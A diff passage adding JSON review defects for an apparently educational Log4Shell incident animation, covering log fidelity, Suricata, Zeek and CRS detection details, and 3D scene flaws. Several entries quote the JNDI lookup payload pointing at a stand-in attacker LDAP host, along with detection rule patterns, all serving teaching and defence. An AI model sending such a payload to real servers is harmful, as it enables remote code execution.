+      "observed": "Suricata rule sid 1000101 (log4j-evt-1): 'Use it to count scans ... Suricata must see the decrypted traffic behind the gateway.'",
+      "expected": "At this place the rule cannot match its own sample. Request 1 is refused with 403 by EDGE-GW-02, and the board says 'The server never sees this request', so it does not appear behind the gateway. The rule needs a sensor that sees the decrypted request before the text filter works (for example TLS termination in front of the filter), or the log line of Nginx must be searched instead.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "content",
+      "repair": "The text names the place of the sensor where both requests can be seen.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-008",
+      "check": "C4",
+      "severity": "S2",
+      "section": "step-1",
+      "observed": "Suricata rules sid 1000101 and 1000102 use '$EXTERNAL_NET any -> $HTTP_SERVERS any', while the text places Suricata behind the reverse proxy.",
+      "expected": "Behind the proxy the source address is EDGE-GW-02, not 198.51.100.42. In the default configuration HOME_NET holds the private ranges and EXTERNAL_NET is '!$HOME_NET' ( https://github.com/OISF/suricata/blob/main-7.0.x/suricata.yaml.in ), so a gateway with a private address does not match and the nested request gives no alert. ET rule 2034647 uses 'any any -> [$HOME_NET,$HTTP_SERVERS] any' ( https://rules.emergingthreats.net/open/suricata-7.0/rules/emerging-exploit.rules ). Use 'any' as the source. The content parts of both rules were tested and are correct.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "content",
+      "repair": "The rules use any instead of EXTERNAL_NET and HTTP_SERVERS and the text says why.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-009",
+      "check": "C3",
+      "severity": "S2",
+      "section": "step-1",
+      "observed": "The Nginx line of request 2 (log4j-evt-2, status 200, 41 bytes) carries 09:55:00 and offset 00:19.380. It is therefore finished before the LDAP connection (09:55:00.412) and before the shell (09:55:01.150).",
+      "expected": "Nginx writes the access log at the end of a request: 'Log phase handlers are called at the very end of request processing' ( https://nginx.org/en/docs/dev/development_guide.html ). The file itself says that the log event waits until the lookup returns, and the class starts the shell during this lookup. The 200 line can therefore not be older than 09:55:01. Change the time to 09:55:01 or later (also in the step-1 board tooltip '09:55:00 UTC') and explain that the gateway line appears after the Zeek and auditd records, or say that the service logs asynchronously.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "content",
+      "repair": "The access line of request 2 is dated 09:55:01, after the shell, with an explanation.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-010",
+      "check": "C5",
+      "severity": "S2",
+      "section": "step-2",
+      "observed": "description: 'follow Step #2 / Link #2 (LDAP TO THE INTERNET, RESP TCP 1389) from Node 2 (EDGE-GW-02) to Node 3 (APP-JVM-01)'.",
+      "expected": "Contradicts diagramAlignment of the same step ('arrow 3 leads from the process java on APP-JVM-01 to the attacker. The direction matters'), log4j-evt-3 (source java, target attacker) and the clip. The LDAP connection goes from java, PID 4418, to 198.51.100.42:1389.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "process",
+      "repair": "The diagram draws arrow N from the event of step N; texts use the same number; station A checks it.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-011",
+      "check": "C5",
+      "severity": "S2",
+      "section": "step-3",
+      "observed": "description: 'follow Step #3 / Link #3 (CLASS FILE DOWNLOAD) from Node 3 (APP-JVM-01) to Node 4 (java, PID 4418)'.",
+      "expected": "Contradicts diagramAlignment ('arrow 4 is the download from the attacker to the process java') and log4j-evt-4 (java to attacker, HTTP port 8888). The download runs between java and 198.51.100.42:8888.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "process",
+      "repair": "The diagram draws arrow N from the event of step N; texts use the same number; station A checks it.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-012",
+      "check": "C5",
+      "severity": "S2",
+      "section": "step-4",
+      "observed": "description: 'follow Step #4 / Link #4' for the denied outbound connection.",
+      "expected": "diagramAlignment calls the same arrow number 6 ('arrow 6 ends at FW-EGRESS-01') and uses number 4 for the class download. The reader looks at the wrong arrow. Use one numbering in the whole file.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "process",
+      "repair": "The diagram draws arrow N from the event of step N; texts use the same number; station A checks it.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-013",
+      "check": "C1",
+      "severity": "S2",
+      "section": "step-2",
+      "observed": "Board tooltips l42-sub and l42-plain: after StrSubstitutor.replace() 'the disguise is gone', the text after this call is '${jndi:ldap://198.51.100.42:1389/a}', and Interpolator and JndiLookup are later calls.",
+      "expected": "In 2.14.1 replace() does not return this text. Its method substitute() solves the inner part to the variable name 'jndi:ldap://198.51.100.42:1389/a' and then calls resolveVariable(), which calls Interpolator.lookup() and JndiLookup.lookup(), before replace() returns (https://github.com/apache/logging-log4j2/blob/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/StrSubstitutor.java ). Say 'inside this call' or 'intermediate state', not 'text after this call'.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "content",
+      "repair": "The tooltips say that substitute() solves the inner part and resolves the variable inside the same call.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-014",
+      "check": "C1",
+      "severity": "S3",
+      "section": "step-2",
+      "observed": "Clip 2 shows an application log that already contains 'WARN Unsupported X-Api-Version: ' with a cursor, and the board says 'The line in the application log is still unfinished'.",
+      "expected": "PatternLayout formats the whole event into a StringBuilder and only then hands it over for writing (https://github.com/apache/logging-log4j2/blob/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/layout/PatternLayout.java , toSerializable). While the lookup runs, no part of this line is in the log file. Show an empty log or call it the line in memory.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "content",
+      "repair": "Clip and board show that no line of this request is written yet.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-015",
+      "check": "C1",
+      "severity": "S3",
+      "section": "step-2",
+      "observed": "'All versions from 2.0-beta9 to 2.14.1 behave like this' (also tooltip l44-r14 in step 4).",
+      "expected": "Apache gives the affected versions as [2.0-beta9, 2.3.1), [2.4, 2.12.2) and [2.13.0, 2.15.0) ( https://logging.apache.org/security.html ). The fixed lines 2.3.1 and 2.12.2 are excepted, as the spec AFFECTED in the same file says.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "content",
+      "repair": "The fixed lines 2.3.1 and 2.12.2 are named as exceptions.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-016",
+      "check": "C1",
+      "severity": "S3",
+      "section": "step-4",
+      "observed": "'CISA names 2.17.1 for Java 8, 2.12.4 for Java 7 and 2.3.2 for Java 6.' The only CISA source on repair in the file is AA21-356A.",
+      "expected": "The sentence is correct, but AA21-356A names 2.17.0 and 2.12.3. The three versions are on another CISA page, which is not in the source list: 'Organizations are urged to upgrade to Log4j 2.17.1 (Java 8), 2.12.4 (Java 7) and 2.3.2 (Java 6)', https://www.cisa.gov/news-events/news/apache-log4j-vulnerability-guidance . Add it.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "content",
+      "repair": "The CISA guidance page that names the three versions is in the source list and cited.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-017",
+      "check": "C2",
+      "severity": "S3",
+      "section": "step-3",
+      "observed": "The auditd SYSCALL record leaves out a0 to a3, items, suid, fsuid, egid, sgid and fsgid. It is not marked as shortened, although the Zeek samples are.",
+      "expected": "The kernel always writes 'a0=%lx a1=%lx a2=%lx a3=%lx items=%d' and then ppid, pid, auid, uid, gid, euid, suid, fsuid, egid, sgid, fsgid ( https://github.com/torvalds/linux/blob/v5.10/kernel/auditsc.c , https://github.com/torvalds/linux/blob/v5.10/kernel/audit.c ). Add the fields or the note 'shortened'.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "content",
+      "repair": "The auditd record has all fields that the kernel always writes.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-018",
+      "check": "C2",
+      "severity": "S3",
+      "section": "step-4",
+      "observed": "The netfilter line goes from 'OUT=eth0' directly to 'SRC=' and has no field MAC=.",
+      "expected": "For a forwarded packet with an input interface the kernel writes 'MAC=' between OUT= and SRC= (dump_ipv4_mac_header, https://github.com/torvalds/linux/blob/v5.10/net/ipv4/netfilter/nf_log_ipv4.c ). Add it or mark the line as shortened.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "content",
+      "repair": "The netfilter line has the MAC field.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-019",
+      "check": "C2",
+      "severity": "S3",
+      "section": "step-2",
+      "observed": "ldap_search.log of Zeek is shown as a normal log in December 2021, without a note.",
+      "expected": "The LDAP scripts are part of Zeek only from version 6.1 on (scripts/base/protocols/ldap/main.zeek exists at tag v6.1.0 and not at v6.0.0, https://github.com/zeek/zeek/tree/v6.1.0/scripts/base/protocols/ldap ). Tell the reader that this evidence needs Zeek 6.1 or later or a separate LDAP package.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "content",
+      "repair": "The text says that the LDAP scripts are part of Zeek from version 6.1.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-020",
+      "check": "C2",
+      "severity": "S3",
+      "section": "step-1",
+      "observed": "sourceType is IDS_ALERT for the two Nginx access log lines (evt-1, evt-2) and MEMORY_SCAN for the application log line (evt-7, step 4).",
+      "expected": "The field protocolOrEventId of the same events says 'Nginx access log' and 'Application log'. Neither is an IDS alert or a memory scan. Use a type for web server or application logs.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "content",
+      "repair": "A new source type SERVER_LOG marks web server and application logs.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-021",
+      "check": "C5",
+      "severity": "S3",
+      "section": "step-3",
+      "observed": "The storyMapping 'Camera in the corner' names 'Zeek conn.log and the auditd execve record'.",
+      "expected": "The step text, the key spec EVIDENCE and log4j-evt-4 use Zeek http.log for this step.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "content",
+      "repair": "The mapping names http.log, as the step does.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-022",
+      "check": "C5",
+      "severity": "S3",
+      "section": "memory-forensics",
+      "observed": "The memory block with the key jndi has status 'patched'.",
+      "expected": "Its own description says 'This is the normal state of 2.14.1', and the board tooltip says 'no trace of the attacker'. Nothing was patched. Use a neutral status such as 'vulnerable'.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "content",
+      "repair": "The block has the new status vulnerable.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-023",
+      "check": "C2",
+      "severity": "S3",
+      "section": "memory-forensics",
+      "observed": "The hex previews show only zero bytes after the text (jndi: 8 zero bytes, lower: 6 zero bytes).",
+      "expected": "For lower, 6 zero bytes of padding are plausible. For jndi, a char[4] ends exactly at an 8-byte border (16 + 8 bytes), so the next bytes are normally the mark word of the next object, 01 00 00 00 00 00 00 00 when unlocked ( https://github.com/openjdk/jdk8u/blob/jdk8u181-b13/hotspot/src/share/vm/oops/markOop.hpp , unlocked_value = 1). Show only the 8 text bytes or a realistic following header.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "fact-reviewer-b01",
+      "cause": "content",
+      "repair": "The preview shows the mark word of the next object after the text.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-024",
+      "check": "D4",
+      "severity": "S2",
+      "section": "step-2",
+      "observed": "scene3-4-director, scene3-5-director and scene3-8-view_c: the clerk holds the handset in front of her nose and mouth with her hand between phone and face; it is not at her ear. The same happens in scene1-3-director, where the forearm covers her face, and in scene1-7-view_b, where the handset covers the middle of the face.",
+      "expected": "The earpiece lies against the ear and the mouthpiece is near the mouth, with the face visible.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "blind-reviewer-b01",
+      "cause": "motion-kit",
+      "repair": "The kit has call(), which keeps a telephone at the ear while the head moves.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-025",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-2",
+      "observed": "scene3-5-director: the red person holds the mobile phone in front of the eye, as if taking a photo. The same is visible in scene1-3-director.",
+      "expected": "The mobile phone is held at the side of the head, against the ear.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "blind-reviewer-b01",
+      "cause": "motion-kit",
+      "repair": "The kit has call(), which keeps a telephone at the ear while the head moves.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-026",
+      "check": "D4",
+      "severity": "S2",
+      "section": "step-2",
+      "observed": "scene3-4-director and scene3-8-view_c: the pen stands upright at an angle on the logbook page with nobody holding it. It also stands alone in scene1-1-director, scene1-7-view_b and scene5-1-director to scene5-3-director.",
+      "expected": "The pen lies flat on the book or desk when it is not in use.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "blind-reviewer-b01",
+      "cause": "scene",
+      "repair": "In the overview the pen now lies flat on the counter between book and telephone until the clerk picks it up, and it is laid down flat at the same place.",
+      "closedInRound": 4
+    },
+    {
+      "id": "D-027",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-2",
+      "observed": "scene3-1-director, scene3-3-director and scene3-7-view_b: the clerk is writing, but there is no clearly visible pen in her hand; it looks as if she points at the page. The same applies to scene1-2-director, scene1-6-view_a, scene5-4-director and scene5-8-view_c.",
+      "expected": "A pen is visible between the fingers with its tip on the line being written.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "blind-reviewer-b01",
+      "cause": "model-kit",
+      "repair": "The pen is larger and blue and lies between thumb and forefinger.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-028",
+      "check": "D4",
+      "severity": "S2",
+      "section": "memory-forensics",
+      "observed": "scene6-1-director compared with scene6-2-director: the red labelled block shows on top of the closed grey lid, but once the lid is open it sits at the same place inside the box. It goes through the closed lid.",
+      "expected": "The block is fully inside the box and hidden while the lid is closed.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "blind-reviewer-b01",
+      "cause": "scene",
+      "repair": "The case is higher and the block lies fully inside below the closed lid.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-029",
+      "check": "D4",
+      "severity": "S2",
+      "section": "memory-forensics",
+      "observed": "scene6-4-director and scene6-8-view_c: while the inspector holds the green lid, his sleeve stretches from the shoulder and body to the hand like a sheet, and the arm has no readable elbow. The same happens with the grey lid in picture 5 of scene6-strip-phase1.",
+      "expected": "The arm keeps its thickness and has a clear upper arm, elbow and forearm.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "blind-reviewer-b01",
+      "cause": "model-kit",
+      "repair": "Sleeves are modelled with open arms and keep their thickness when the arm is raised.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-030",
+      "check": "D4",
+      "severity": "S3",
+      "section": "memory-forensics",
+      "observed": "scene6-3-director and scene6-7-view_b: black slits open in the white coat at the armpit and at the waist.",
+      "expected": "The coat stays closed, with normal folds.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "blind-reviewer-b01",
+      "cause": "model-kit",
+      "repair": "The coat is one closed surface with soft weights between trunk and legs.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-031",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-1",
+      "observed": "scene2-3-director and scene2-7-view_b: the rejected parcel in the red bin cuts through the front wall; its lower corner is visible below the rim, in front of the wall.",
+      "expected": "The parcel lies inside the bin and the front wall covers its lower part.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "blind-reviewer-b01",
+      "cause": "scene",
+      "repair": "The bin is larger and the parcel is put down in its middle.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-032",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-2",
+      "observed": "scene3-4-director and scene3-8-view_c: the coiled phone cord is a straight row of separate black dashes with gaps between them.",
+      "expected": "A continuous coiled cord that hangs slightly.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "blind-reviewer-b01",
+      "cause": "scene",
+      "repair": "Each piece of the cord reaches to the next one, so it stays continuous when stretched.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-033",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-2",
+      "observed": "scene3-1-director to scene3-5-director: the line from the desk phone is a stiff grey bar that ends with a small kink at the back edge of the desk and does not visibly lead to the wall box.",
+      "expected": "A flexible cable that lies on the desk and visibly runs to the wall box.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "blind-reviewer-b01",
+      "cause": "scene",
+      "repair": "A hanging cable runs over the desk to the wall box.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-034",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-4",
+      "observed": "scene5-1-director, scene5-2-director and scene5-6-view_a: the signal lamp above the wall cabinet is a plain ball without a socket or cable and seems to float in front of the wall.",
+      "expected": "A lamp with a base on the wall or on the cabinet.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "blind-reviewer-b01",
+      "cause": "scene",
+      "repair": "The lamp has a holder and a cable on the wall.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-035",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-4",
+      "observed": "scene5-8-view_c and scene5-4-director: there is a black hole at the wrist of the clerk's writing hand.",
+      "expected": "A closed join between hand and sleeve.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "blind-reviewer-b01",
+      "cause": "model-kit",
+      "repair": "The forearm continues inside the sleeve, so no gap shows at the wrist.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-036",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-4",
+      "observed": "scene5-4-director, scene5-5-director and scene5-8-view_c: the technician's helmet is tipped far forward and sits on the head like a loose hat.",
+      "expected": "The helmet sits firmly on the head and follows its tilt.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "blind-reviewer-b01",
+      "cause": "model-kit",
+      "repair": "The helmet has a rim and brim and sits level on the head.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-037",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-4",
+      "observed": "scene5-4-director and scene5-8-view_c: the red book does not fit in the wooden tray; it lies askew over the rim and sticks out.",
+      "expected": "The book lies flat in a tray that is big enough.",
+      "state": "FIXED",
+      "foundInRound": 2,
+      "foundBy": "blind-reviewer-b01",
+      "cause": "scene",
+      "repair": "The crate is larger and the book lies flat inside it.",
+      "closedInRound": 3
+    },
+    {
+      "id": "D-038",
+      "check": "C3",
+      "severity": "S1",
+      "section": "step-2",
+      "observed": "Step-2 board note and tooltip l42-note: 'The log file has no line of this request yet, but Zeek already shows service ldap_tcp in conn.log.' and 'So the network record is the first trace of the attack.' Clip 2, beat 4, shows a filled 'Zeek conn.log' card next to 'no line of this request yet'.",
+      "expected": "Zeek does not write conn.log when a connection opens. It writes the entry when the connection state is removed: 'event connection_state_remove ... Log::write(Conn::LOG, c$conn)' (https://raw.githubusercontent.com/zeek/zeek/v7.0.0/scripts/base/protocols/conn/main.zeek), and after a normal close it waits 'tcp_close_delay = 5 secs' (https://raw.githubusercontent.com/zeek/zeek/v7.0.0/scripts/base/init-bare.zeek). The ts field is only the start time of the connection. While the lookup is still running, conn.log has no entry. ldap_search.log is written earlier, when the search result is complete (SEARCH_RESULT_DONE in scripts/base/protocols/ldap/main.zeek). Use that log here, or say that the connection starts before the application line is written and that conn.log gets its entry after the connection ends.",
+      "state": "FIXED",
+      "foundInRound": 3,
+      "foundBy": "fact-reviewer-b01-r3",
+      "cause": "content",
+      "repair": "Board, tooltip, clip and step text now name ldap_search.log, which Zeek writes when the search is answered, and say that conn.log follows when the connection ends.",
+      "closedInRound": 4
+    },
+    {
+      "id": "D-039",
+      "check": "C2",
+      "severity": "S2",
+      "section": "step-2",
+      "observed": "detectionAndEvidence (repeated in the explanation of log4j-evt-3): 'Zeek (version 6.1 or later) writes ... an entry to ldap_search.log with base_object a.' The sample uses the fields scope, base_object and result.",
+      "expected": "These singular field names exist only from Zeek 6.2 on. In 6.1.0 the fields are 'scopes: set[string]', 'base_objects: vector of string' and 'results: set[string]' (https://raw.githubusercontent.com/zeek/zeek/v6.1.0/scripts/base/protocols/ldap/main.zeek). The 6.2.0 NEWS says 'base_objects: vector of string is now base_object: string' (https://raw.githubusercontent.com/zeek/zeek/v6.2.0/NEWS). A reader with 6.1 searches for a field that does not exist. Say 6.2 or later for ldap_search.log. The service value ldap_tcp in conn.log is correct from 6.1 on.",
+      "state": "FIXED",
+      "foundInRound": 3,
+      "foundBy": "fact-reviewer-b01-r3",
+      "cause": "content",
+      "repair": "The step text and the event now say Zeek 6.2 or later for the field names of ldap_search.log.",
+      "closedInRound": 4
+    },
+    {
+      "id": "D-040",
+      "check": "C1",
+      "severity": "S2",
+      "section": "step-1",
+      "observed": "'Rule 944150 of the OWASP Core Rule Set recognises nested expressions, but it was not enabled here.' Also in the mitigation of log4j-evt-2 ('which was not enabled on this gateway') and on the step-1 board. The story takes place on 28 December 2021.",
+      "expected": "Rule 944150 did not exist on that day, so nobody could have enabled it. The pull request was opened on 2022-01-07 with the numbers 944140 and 944141, the commit 'Changed rule numbers to 94415x' is from 2022-04-05, and the merge is from 2022-04-06 (https://api.github.com/repos/coreruleset/coreruleset/pulls/2349 and its /commits). It is missing in the files of v3.3.2 to v3.3.5 and present in v4.0.0 (published 2024-02-14). In December 2021 CRS offered the separate rule 1005 in its blog, which also finds nested '${' (https://coreruleset.org/20211213/crs-and-log4j-log4shell-cve-2021-44228/). Name rule 1005 as the one not enabled, or say that 944150 came later.",
+      "state": "FIXED",
+      "foundInRound": 3,
+      "foundBy": "fact-reviewer-b01-r3",
+      "cause": "content",
+      "repair": "The text now names CRS rule 1005 of December 2021 as the rule that was not enabled and says that rule 944150 came later. The CRS article is a new source.",
+      "closedInRound": 4
+    },
+    {
+      "id": "D-041",
+      "check": "C5",
+      "severity": "S2",
+      "section": "memory-forensics",
+      "observed": "story: 'The old case holds three ordinary tools and a red telephone handset ... The new case holds the same four tools, and the place of the handset is empty.'",
+      "expected": "Contradiction inside the file. If the handset is missing, the new case holds three tools, not four. Phase 3 of the same section says 'The new case holds the same three tools.' Write 'the same three tools' in the story.",
+      "state": "FIXED",
+      "foundInRound": 3,
+      "foundBy": "fact-reviewer-b01-r3",
+      "cause": "content",
+      "repair": "The story now says that the new case holds the same three tools.",
+      "closedInRound": 4
+    },
+    {
+      "id": "D-042",
+      "check": "C2",
+      "severity": "S3",
+      "section": "step-2",
+      "observed": "log4j-evt-3 is dated 28 December 2021 (ts 1640685300) and is labelled 'format of Zeek 6.1 and later'. The machine list presents this Zeek as the sensor of the story.",
+      "expected": "Zeek 6.1.0 was published on 2023-10-13 (https://api.github.com/repos/zeek/zeek/releases/tags/v6.1.0), so a sensor of December 2021 could not write this format. The version is named, but not that it is newer than the story. Add a short note, for example that the sample shows how a current Zeek would record this traffic.",
+      "state": "FIXED",
+      "foundInRound": 3,
+      "foundBy": "fact-reviewer-b01-r3",
+      "cause": "process",
+      "repair": "The note was written, but a shared helper replaced the text of every event with the text of its step. The scenario now keeps its own event texts (ownEventTexts), and the step text says that this Zeek is newer than the story. Check A3 demands own event texts from now on.",
+      "closedInRound": 5
+    },
+    {
+      "id": "D-043",
+      "check": "C1",
+      "severity": "S3",
+      "section": "step-1",
+      "observed": "Board tooltip l41-crs: 'This rule looks at the form of the text, not at one word.'",
+      "expected": "The expression of rule 944150 looks for both: a nested '${' or the words jndi or ctx after '${' ('...|jndi|ctx)', https://raw.githubusercontent.com/coreruleset/coreruleset/main/rules/REQUEST-944-APPLICATION-ATTACK-JAVA.conf). Say 'not only at one word'.",
+      "state": "FIXED",
+      "foundInRound": 3,
+      "foundBy": "fact-reviewer-b01-r3",
+      "cause": "content",
+      "repair": "The tooltip now says that the rule looks at the form of the text and not only at one word.",
+      "closedInRound": 4
+    },
+    {
+      "id": "D-044",
+      "check": "C5",
+      "severity": "S3",
+      "section": "step-1",
+      "observed": "Clip 1, beat 2: 'Request 1: ${jndi:ldap://198.51.100.42:1389/a, answered with HTTP 403.' The closing bracket is missing.",
+      "expected": "The raw log of log4j-evt-1, the board tooltip l41-t1 and the log lines in the same clip show '${jndi:ldap://198.51.100.42:1389/a}'.",
+      "state": "FIXED",
+      "foundInRound": 3,
+      "foundBy": "fact-reviewer-b01-r3",
+      "cause": "content",
+      "repair": "The closing bracket was added to the header text in clip 1.",
+      "closedInRound": 4
+    },
+    {
+      "id": "D-045",
+      "check": "D4",
+      "severity": "S2",
+      "section": "memory-forensics",
+      "observed": "scene6-4-director and scene6-8-view_c: the green-gloved hand on the raised lid of the green box merges with the lid. Fingers are on the inner side, another green piece sticks out at the upper left, and the white cuff shows behind the lid, so the hand seems to go through the panel.",
+      "expected": "The hand should grip the edge of the lid, with the thumb on one side, the fingers on the other, and nothing passing through the panel.",
+      "surface": "3d",
+      "state": "FIXED",
+      "foundInRound": 3,
+      "foundBy": "blind-reviewer-b01-r3",
+      "cause": "motion-kit",
+      "repair": "A hand can now turn together with the lid it holds. The palm lies against the free edge and the fingers bend over the outer face, and the investigator stands beside the hinge.",
+      "closedInRound": 4
+    },
+    {
+      "id": "D-046",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-2",
+      "observed": "scene3-1-director, also scene3-strip-phase1 pictures 1 and 2 and scene3-strip-phase2 pictures 2 and 3: when the clerk writes at the right edge of the book, the arm crosses the chest from a raised, pointed shoulder. The upper arm almost disappears and the shoulder looks folded.",
+      "expected": "The clerk should turn or step towards the writing place, with a round shoulder and a visible upper arm and elbow.",
+      "surface": "3d",
+      "state": "FIXED",
+      "foundInRound": 3,
+      "foundBy": "blind-reviewer-b01-r3",
+      "cause": "motion-kit",
+      "repair": "The trunk now turns when an arm crosses the body, and the elbow hangs down instead of behind the shoulder.",
+      "closedInRound": 4
+    },
+    {
+      "id": "D-047",
+      "check": "D4",
+      "severity": "S3",
+      "section": "memory-forensics",
+      "observed": "scene6-5-director and scene6-strip-phase3 pictures 9 to 12: the arm that reaches across into the green box starts from a sharp, pinched shoulder corner and looks like a bent tube.",
+      "expected": "The nearer arm should reach into the box, or the upper body should turn so that the shoulder keeps its round form.",
+      "surface": "3d",
+      "state": "FIXED",
+      "foundInRound": 3,
+      "foundBy": "blind-reviewer-b01-r3",
+      "cause": "motion-kit",
+      "repair": "The investigator steps next to the box and reaches in with the near arm. The trunk turns when an arm has to cross.",
+      "closedInRound": 4
+    },
+    {
+      "id": "D-048",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-3",
+      "observed": "scene4-3-director and scene4-7-view_b: the red person holds the big red box with flat, open hands on its sides, in front of the body and without support from below. The box seems to stick to the palms and has no weight.",
+      "expected": "The hands should be under the lower edges or hold handles, with the box close to the body.",
+      "surface": "3d",
+      "state": "FIXED",
+      "foundInRound": 3,
+      "foundBy": "blind-reviewer-b01-r3",
+      "cause": "motion-kit",
+      "repair": "Two hands now slide under the lower edges once a load is lifted, and the load is carried upright and closer to the body.",
+      "closedInRound": 4
+    },
+    {
+      "id": "D-049",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-1",
+      "observed": "scene2-4-director and scene2-8-view_c: the clerk carries the parcel tilted, with the visible hand flat on its side, while the lower legs cross and the feet almost overlap. The turn looks unstable.",
+      "expected": "The clerk should hold the parcel from below and turn with separate small steps, with the feet apart.",
+      "surface": "3d",
+      "state": "FIXED",
+      "foundInRound": 3,
+      "foundBy": "blind-reviewer-b01-r3",
+      "cause": "motion-kit",
+      "repair": "The clerk turns with planted steps, both hands stay low at the sides of the parcel, and a planted foot never points far from the body.",
+      "closedInRound": 6
+    },
+    {
+      "id": "D-050",
+      "check": "D4",
+      "severity": "S3",
+      "section": "briefing",
+      "observed": "scene1-3-director and scene1-strip-phase3 pictures 5 to 12: the red person stands at the back of the van with crossed legs for the whole phone call, leaning a little, but no clear contact with the van is visible. The pose looks frozen in the middle of a step.",
+      "expected": "The person should stand on both feet or lean visibly against the van, with small weight shifts during the call.",
+      "surface": "3d",
+      "state": "FIXED",
+      "foundInRound": 3,
+      "foundBy": "blind-reviewer-b01-r3",
+      "cause": "motion-kit",
+      "repair": "The feet stayed in the walking direction when a turn began before the walk had ended. They now follow the hips, and standing people shift their weight. Check B9 measures this from now on.",
+      "closedInRound": 4
+    },
+    {
+      "id": "D-051",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-4",
+      "observed": "scene5-1-director, scene5-3-director and scene5-7-view_b: through the window, the brown outside wall ends in a plain white area without floor, sky or shadow. The same white strip is visible in scene3-6-view_a and scene3-7-view_b.",
+      "expected": "The outside wall should continue across the whole window, or there should be a recognisable background.",
+      "surface": "3d",
+      "state": "FIXED",
+      "foundInRound": 3,
+      "foundBy": "blind-reviewer-b01-r3",
+      "cause": "scene",
+      "repair": "Street, outside wall, office floor and walls now go past the edge of every camera view.",
+      "closedInRound": 4
+    },
+    {
+      "id": "D-052",
+      "check": "C1",
+      "severity": "S1",
+      "section": "step-1",
+      "observed": "'The project OWASP Core Rule Set had published rule 1005 on 13 December 2021, which recognises nested expressions.' The sentence stands in the description of step 1, in howItWorksInPractice of step 1 and in the explanations of log4j-evt-1 and log4j-evt-2.",
